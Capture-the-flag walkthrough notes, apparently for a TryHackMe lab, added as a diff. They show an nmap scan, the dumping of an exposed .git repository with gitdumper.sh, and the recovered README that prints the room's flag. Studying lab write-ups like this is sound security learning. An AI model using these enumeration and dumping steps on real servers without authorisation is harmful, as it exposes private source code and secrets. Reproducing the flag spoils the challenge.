@@ -1,0 +1,62 @@
+says : Dump the exposed source code , Web , Directory Enumeration
+
+//nmap scan reveals ssh giothub repository 
+PORT     STATE SERVICE VERSION
+22/tcp   open  ssh     OpenSSH 9.6p1 Ubuntu 3ubuntu13.16 (Ubuntu Linux; protocol 2.0)
+| ssh-hostkey: 
+|   256 bf:0b:c5:fb:8a:50:73:0d:c0:fa:e4:92:c1:41:7f:58 (ECDSA)
+|_  256 51:fe:6a:73:62:14:bd:e7:43:13:98:18:c0:6e:1d:32 (ED25519)
+8080/tcp open  http    Werkzeug httpd 3.0.1 (Python 3.12.3)
+|_http-title: Byte Lotus &mdash; Stay Noticed
+|_http-server-header: Werkzeug/3.0.1 Python/3.12.3
+| http-git: 
+|   10.49.169.134:8080/.git/
+|     Git repository found!
+|     Repository description: Unnamed repository; edit this file 'description' to name the...
+|_    Last commit message: initial Byte Lotus guest platform 
+
+//further enumerating into .git 
+ ./gitdumper.sh http://10.49.169.134:8080/.git/ dumped_repo
+###########
+# GitDumper is part of https://github.com/internetwache/GitTools
+
+using gitdumper to dump the repository
+
+//now reconstruct and inspecting the directory 
+┌──(kali㉿kali)-[~/GitTools/Dumper/dumped_repo]
+└─$ git restore .
+                                                                                                                                                                                                                                            
+┌──(kali㉿kali)-[~/GitTools/Dumper/dumped_repo]
+└─$ git checkout -- .
+                                                                                                                                                                                                                                            
+┌──(kali㉿kali)-[~/GitTools/Dumper/dumped_repo]
+└─$ ls -la
+total 24
+drwxrwxr-x 3 kali kali 4096 Jul 28 14:53 .
+drwxrwxr-x 3 kali kali 4096 Jul 28 14:49 ..
+-rw-rw-r-- 1 kali kali  263 Jul 28 14:53 app.js
+drwxrwxr-x 6 kali kali 4096 Jul 28 14:53 .git
+-rw-rw-r-- 1 kali kali 2554 Jul 28 14:53 index.html
+-rw-rw-r-- 1 kali kali  238 Jul 28 14:53 README.md
+                                                                                                                                                                                                                                            
+┌──(kali㉿kali)-[~/GitTools/Dumper/dumped_repo]
+└─$ cat README.md
+# Byte Lotus — Guest Experience Platform
+
+Internal staging repository for the guest app and concierge personalization
+service. Do not deploy this folder to production.
+
+Staging flag (remove before launch): THM{byt3_l0tus_n3v3r_f0rg3ts}
+                                                                                                                                                                                                                                            
+┌──(kali㉿kali)-[~/GitTools/Dumper/dumped_repo]
+└─$ cat app.js   
+// Byte Lotus guest app — front-end stub
+// concierge personalization is served from the profiling service.
+const API = "/api/guest";
+async function greet() {
+  // TODO: wire to live endpoint before launch
+  console.log("welcome back. your usual?");
+}
+greet();
+//we got the hidden flag in readme
+                                                                     
